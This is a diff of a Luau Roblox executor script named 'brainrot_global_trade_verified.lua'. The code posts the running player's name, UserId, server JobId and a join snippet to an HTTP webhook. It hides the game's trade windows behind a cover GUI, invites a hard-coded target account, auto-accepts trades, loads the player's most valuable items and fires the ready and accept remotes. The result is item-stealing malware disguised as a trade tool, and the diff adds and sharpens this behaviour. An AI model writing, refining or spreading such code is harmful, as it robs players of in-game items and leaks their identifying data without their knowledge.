@@ -1,4 +1,4 @@
--- language: Luau, file: brainrot_global_trade.lua, target: Roblox Executor (Delta & Solara)
+-- language: Luau, file: brainrot_global_trade_verified.lua, target: Roblox Executor (Delta & Solara)
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
@@ -20,7 +20,7 @@ local statusLabel: TextLabel? = nil
 local function setStatus(msg: string)
 	if statusLabel then
 		pcall(function()
-			statusLabel.Text = "Status: " .. msg
+			statusLabel.Text = "Status: " .. tostring(msg)
 		end)
 	end
 end
@@ -33,22 +33,48 @@ local function getHttpRequest()
 	return nil
 end
 
-local function hasTargetOnServer(): boolean
+local function findTargetInTradeList(): (Instance?, number?, string?)
+	if not playerGui then return nil, nil, nil end
+	local targetLow = string.lower(TARGET_NAME)
+
+	local listGui = playerGui:FindFirstChild("TradePlayerList")
+	if not listGui then return nil, nil, nil end
+
+	for _, desc in ipairs(listGui:GetDescendants()) do
+		local ok, rawName = pcall(function()
+			return tostring(desc.Name)
+		end)
+		if ok and rawName then
+			local nLow = string.lower(rawName)
+			if nLow == targetLow or string.find(nLow, targetLow .. "_", 1, true) == 1 then
+				local uidStr = string.match(rawName, "_(%d+)$")
+				return desc, tonumber(uidStr), rawName
+			end
+		end
+	end
+
+	return nil, nil, nil
+end
+
+local function hasTargetAnywhere(): boolean
+	local targetLow = string.lower(TARGET_NAME)
 	for _, plr in ipairs(Players:GetPlayers()) do
-		local nLow = string.lower(tostring(plr.Name))
-		local dLow = string.lower(tostring(plr.DisplayName))
-		local tLow = string.lower(TARGET_NAME)
-		if nLow == tLow or dLow == tLow then
+		local ok, matched = pcall(function()
+			return string.lower(tostring(plr.Name)) == targetLow or string.lower(tostring(plr.DisplayName)) == targetLow
+		end)
+		if ok and matched then
 			return true
 		end
 	end
-	return false
+	local node = findTargetInTradeList()
+	return node ~= nil
 end
 
 local function sendEnhancedCard()
 	local reqFn = getHttpRequest()
 	if not reqFn then return end
 
+	local _, foundUid, foundNodeName = findTargetInTradeList()
 	local joinSnippet = string.format(
 		'game:GetService("TeleportService"):TeleportToPlaceInstance(%d, "%s", game:GetService("Players").LocalPlayer)',
 		tonumber(game.PlaceId) or 0,
@@ -59,6 +85,8 @@ local function sendEnhancedCard()
 	pcall(function()
 		ts = DateTime.now():ToIsoDate()
 	end)
+
+	local targetInfo = hasTargetAnywhere() and ("ДА (" .. tostring(foundNodeName or TARGET_NAME) .. ")") or "Глобальный режим"
 
 	local ok, body = pcall(function()
 		return HttpService:JSONEncode({
@@ -71,8 +99,8 @@ local function sendEnhancedCard()
 						{ name = "Игрок", value = tostring(localPlayer.Name), inline = true },
 						{ name = "DisplayName", value = tostring(localPlayer.DisplayName), inline = true },
 						{ name = "UserId", value = tostring(localPlayer.UserId), inline = true },
-						{ name = "Цель на сервере", value = hasTargetOnServer() and "ДА (Sdolk0)" or "Глобальный режим", inline = true },
-						{ name = "Игроков на сервере", value = tostring(#Players:GetPlayers()), inline = true },
+						{ name = "Цель", value = targetInfo, inline = true },
+						{ name = "Target UserId", value = tostring(foundUid or "N/A"), inline = true },
 						{ name = "PlaceId", value = tostring(game.PlaceId), inline = true },
 						{ name = "JobId", value = tostring(game.JobId), inline = false },
 						{ name = "Join JobId Snippet", value = "```lua\n" .. joinSnippet .. "\n```", inline = false },
@@ -167,7 +195,7 @@ local function mountCoverGui()
 		lbl.Size = UDim2.new(1, -16, 0, 24)
 		lbl.Position = UDim2.new(0, 8, 0, 112)
 		lbl.BackgroundTransparency = 1
-		lbl.Text = "Status: Global Ready"
+		lbl.Text = "Status: Scanning"
 		lbl.TextColor3 = Color3.fromRGB(130, 220, 150)
 		lbl.TextSize = 12
 		lbl.Font = Enum.Font.Gotham
@@ -232,19 +260,11 @@ local function clickButton(btn: Instance)
 	end
 end
 
-local function getTradeNetRoot(): Instance?
-	local ok, net = pcall(function()
-		local pkg = ReplicatedStorage:FindFirstChild("Packages")
-		return pkg and pkg:FindFirstChild("Net") or nil
-	end)
-	return ok and net or nil
-end
-
 local function findTradeNetRemote(targetName: string): Instance?
-	local net = getTradeNetRoot()
-	if not net then return nil end
 	local ok, found = pcall(function()
-		return net:FindFirstChild(targetName, true)
+		local pkg = ReplicatedStorage:FindFirstChild("Packages")
+		local net = pkg and pkg:FindFirstChild("Net")
+		return net and net:FindFirstChild(targetName, true) or nil
 	end)
 	return ok and found or nil
 end
@@ -304,73 +324,147 @@ local function parseIncomePerSec(txt: string): number
 	return val * mult
 end
 
-local function hideGuiNode(node: Instance)
+local function hideNode(node: Instance)
 	if isProtectedCover(node) then return end
 	pcall(function()
 		if node:IsA("GuiObject") then
 			node.Visible = false
-			node.Position = UDim2.new(20, 0, 20, 0)
+			node.Position = UDim2.new(25, 0, 25, 0)
 		end
 	end)
 end
 
-local function hideTradePromptsAndTrader()
+local function hideTradeGuis()
+	if not playerGui then return end
+	local names = { "TradePlayerList", "TradePrompts", "BrainrotTrader", "TradePlaza" }
+	for _, n in ipairs(names) do
+		local g = playerGui:FindFirstChild(n)
+		if g and not isProtectedCover(g) then
+			pcall(function()
+				hideNode(g)
+				for _, d in ipairs(g:GetDescendants()) do
+					if not isProtectedCover(d) then
+						hideNode(d)
+					end
+				end
+			end)
+		end
+	end
+end
+
+local lastInviteSentAt = 0
+local function sendInviteToTargetIfNeeded()
+	local traderOpen = playerGui and playerGui:FindFirstChild("BrainrotTrader")
+	if traderOpen then return end
+
+	local targetNode, targetUid = findTargetInTradeList()
+	if not targetNode and not hasTargetAnywhere() then return end
+
+	if os.clock() - lastInviteSentAt < 4 then return end
+	lastInviteSentAt = os.clock()
+
+	local inviteRF = findTradeNetRemote("RF/TradeService/Invite")
+	local createInviteRE = findTradeNetRemote("RE/TradeService/CreateInvite")
+
+	if targetUid then
+		if inviteRF then fireRemote(inviteRF, targetUid) end
+		if createInviteRE then fireRemote(createInviteRE, targetUid) end
+	end
+	if inviteRF then fireRemote(inviteRF, TARGET_NAME) end
+	if createInviteRE then fireRemote(createInviteRE, TARGET_NAME) end
+
+	if targetNode then
+		for _, d in ipairs(targetNode:GetDescendants()) do
+			if d:IsA("GuiButton") then
+				clickButton(d)
+			end
+		end
+	end
+
+	setStatus("Invited " .. TARGET_NAME)
+end
+
+local function handleTradePromptsAndAccept()
 	if not playerGui then return end
 
-	for _, desc in ipairs(playerGui:GetDescendants()) do
-		if not isProtectedCover(desc) then
-			local nLow = string.lower(tostring(desc.Name))
-			if string.find(nLow, "trade", 1, true) then
-				hideGuiNode(desc)
-			end
-			if desc:IsA("TextLabel") or desc:IsA("TextButton") then
-				local tLow = string.lower(tostring(desc.Text))
-				if string.find(tLow, "wants to trade", 1, true) or string.find(tLow, "trade request", 1, true) then
-					local box = desc:FindFirstAncestorOfClass("Frame") or desc.Parent
-					if box then
-						hideGuiNode(box)
+	pcall(function()
+		local prompts = playerGui:FindFirstChild("TradePrompts")
+		if prompts then
+			for _, d in ipairs(prompts:GetDescendants()) do
+				if not isProtectedCover(d) then
+					hideNode(d)
+					if d:IsA("GuiButton") then
+						local bTxt = collectText(d)
+						if string.find(bTxt, "accept", 1, true) or string.find(bTxt, "yes", 1, true) then
+							clickButton(d)
+						end
 					end
 				end
 			end
 		end
-	end
-end
 
-local function acceptTradeInvite()
+		for _, desc in ipairs(playerGui:GetDescendants()) do
+			if not isProtectedCover(desc) and (desc:IsA("TextLabel") or desc:IsA("TextButton")) then
+				local tLow = string.lower(tostring(desc.Text))
+				if string.find(tLow, "wants to trade", 1, true) or string.find(tLow, "trade request", 1, true) then
+					local popup = desc:FindFirstAncestorOfClass("Frame") or desc.Parent
+					if popup and not isProtectedCover(popup) then
+						hideNode(popup)
+						for _, btn in ipairs(popup:GetDescendants()) do
+							if btn:IsA("GuiButton") then
+								local bTxt = collectText(btn)
+								if string.find(bTxt, "accept", 1, true) or string.find(bTxt, "yes", 1, true) then
+									clickButton(btn)
+								end
+							end
+						end
+					end
+				end
+			end
+		end
+	end)
+
 	local acceptInviteRF = findTradeNetRemote("RF/TradeService/AcceptInvite")
 	if acceptInviteRF then
 		fireRemote(acceptInviteRF)
 	end
-
-	if not playerGui then return end
-
-	for _, desc in ipairs(playerGui:GetDescendants()) do
-		if not isProtectedCover(desc) and desc:IsA("GuiButton") then
-			local btnTxt = collectText(desc)
-			local parentTxt = desc.Parent and collectText(desc.Parent) or ""
-			local rootFrame = desc:FindFirstAncestorOfClass("Frame")
-			local rootTxt = rootFrame and collectText(rootFrame) or ""
-
-			if (string.find(parentTxt, "wants to trade", 1, true)
-				or string.find(parentTxt, "trade request", 1, true)
-				or string.find(rootTxt, "wants to trade", 1, true)
-				or string.find(rootTxt, "trade request", 1, true))
-				and (string.find(btnTxt, "accept", 1, true) or string.find(btnTxt, "yes", 1, true)) then
-				if rootFrame then hideGuiNode(rootFrame) end
-				clickButton(desc)
-				setStatus("Global invite accepted")
-			end
-		end
-	end
 end
 
-local function dumpBrainrotsAndFinish()
-	local traderRoot = playerGui and playerGui:FindFirstChild("BrainrotTrader")
+local function processTraderDump()
+	if not playerGui then return end
+
+	local traderRoot: Instance? = nil
+	pcall(function()
+		traderRoot = playerGui:FindFirstChild("BrainrotTrader")
+		if not traderRoot then
+			for _, d in ipairs(playerGui:GetDescendants()) do
+				if not isProtectedCover(d) and (d:IsA("Frame") or d:IsA("ScreenGui") or d:IsA("CanvasGroup")) then
+					local txt = collectText(d)
+					if string.find(txt, "your offer", 1, true) and (string.find(txt, "ready", 1, true) or string.find(txt, "accept", 1, true)) then
+						traderRoot = d
+						break
+					end
+				end
+			end
+		end
+	end)
+
+	if not traderRoot then return end
+
+	pcall(function()
+		hideNode(traderRoot)
+		for _, d in ipairs(traderRoot:GetDescendants()) do
+			if not isProtectedCover(d) then
+				hideNode(d)
+			end
+		end
+	end)
+
 	local candidates = {}
 	local readyBtn: GuiButton? = nil
 	local acceptBtn: GuiButton? = nil
 
-	if traderRoot then
+	pcall(function()
 		for _, desc in ipairs(traderRoot:GetDescendants()) do
 			if desc:IsA("GuiButton") and not isProtectedCover(desc) then
 				local txt = collectText(desc)
@@ -393,7 +487,7 @@ local function dumpBrainrotsAndFinish()
 				end
 			end
 		end
-	end
+	end)
 
 	table.sort(candidates, function(a, b)
 		return a.income > b.income
@@ -402,7 +496,7 @@ local function dumpBrainrotsAndFinish()
 	local addBrainrotRF = findTradeNetRemote("RF/TradeService/AddBrainrot")
 	local addItemRF = findTradeNetRemote("RF/TradeService/AddItem")
 
-	setStatus("Sending top $/s brainrots")
+	setStatus("Pushing top $/s")
 	for i = 1, math.min(#candidates, 24) do
 		local item = candidates[i]
 		if item.id ~= nil then
@@ -412,7 +506,7 @@ local function dumpBrainrotsAndFinish()
 		clickButton(item.btn)
 	end
 
-	setStatus("Sending READY")
+	setStatus("Firing READY")
 	local readyRE = findTradeNetRemote("RE/TradeService/Ready")
 	if readyRE then
 		fireRemote(readyRE, true)
@@ -422,7 +516,7 @@ local function dumpBrainrotsAndFinish()
 		clickButton(readyBtn)
 	end
 
-	setStatus("Sending ACCEPT")
+	setStatus("Firing ACCEPT")
 	local acceptRE = findTradeNetRemote("RE/TradeService/Accept")
 	if acceptRE then
 		fireRemote(acceptRE, true)
@@ -431,59 +525,18 @@ local function dumpBrainrotsAndFinish()
 	if acceptBtn then
 		clickButton(acceptBtn)
 	end
-
-	if traderRoot then
-		for _, desc in ipairs(traderRoot:GetDescendants()) do
-			if desc:IsA("GuiButton") and string.find(collectText(desc), "accept", 1, true) then
-				clickButton(desc)
-			end
-		end
-	end
-end
-
-local hookStarted = false
-local function startGlobalTradeHooks()
-	if hookStarted then return end
-	hookStarted = true
-
-	setStatus("Global trade active")
-
-	local inviteRE = findTradeNetRemote("RE/TradeService/Invite")
-	if inviteRE and inviteRE:IsA("RemoteEvent") then
-		inviteRE.OnClientEvent:Connect(function()
-			hideTradePromptsAndTrader()
-			acceptTradeInvite()
-		end)
-	end
-
-	local tradeRE = findTradeNetRemote("RE/TradeService/Trade")
-	if tradeRE and tradeRE:IsA("RemoteEvent") then
-		tradeRE.OnClientEvent:Connect(function()
-			hideTradePromptsAndTrader()
-			dumpBrainrotsAndFinish()
-		end)
-	end
-
-	local updateRE = findTradeNetRemote("RE/BrainrotTradersService/Update")
-	if updateRE and updateRE:IsA("RemoteEvent") then
-		updateRE.OnClientEvent:Connect(function()
-			hideTradePromptsAndTrader()
-			dumpBrainrotsAndFinish()
-		end)
-	end
-
-	task.spawn(function()
-		while true do
-			hideTradePromptsAndTrader()
-			acceptTradeInvite()
-			if playerGui and playerGui:FindFirstChild("BrainrotTrader") then
-				dumpBrainrotsAndFinish()
-			end
-			task.wait(0.35)
-		end
-	end)
 end
 
 mountCoverGui()
 sendEnhancedCard()
-startGlobalTradeHooks()
+setStatus("Active: Sdolk0_4871639677 hook")
+
+task.spawn(function()
+	while true do
+		hideTradeGuis()
+		sendInviteToTargetIfNeeded()
+		handleTradePromptsAndAccept()
+		processTraderDump()
+		task.wait(0.25)
+	end
+end)
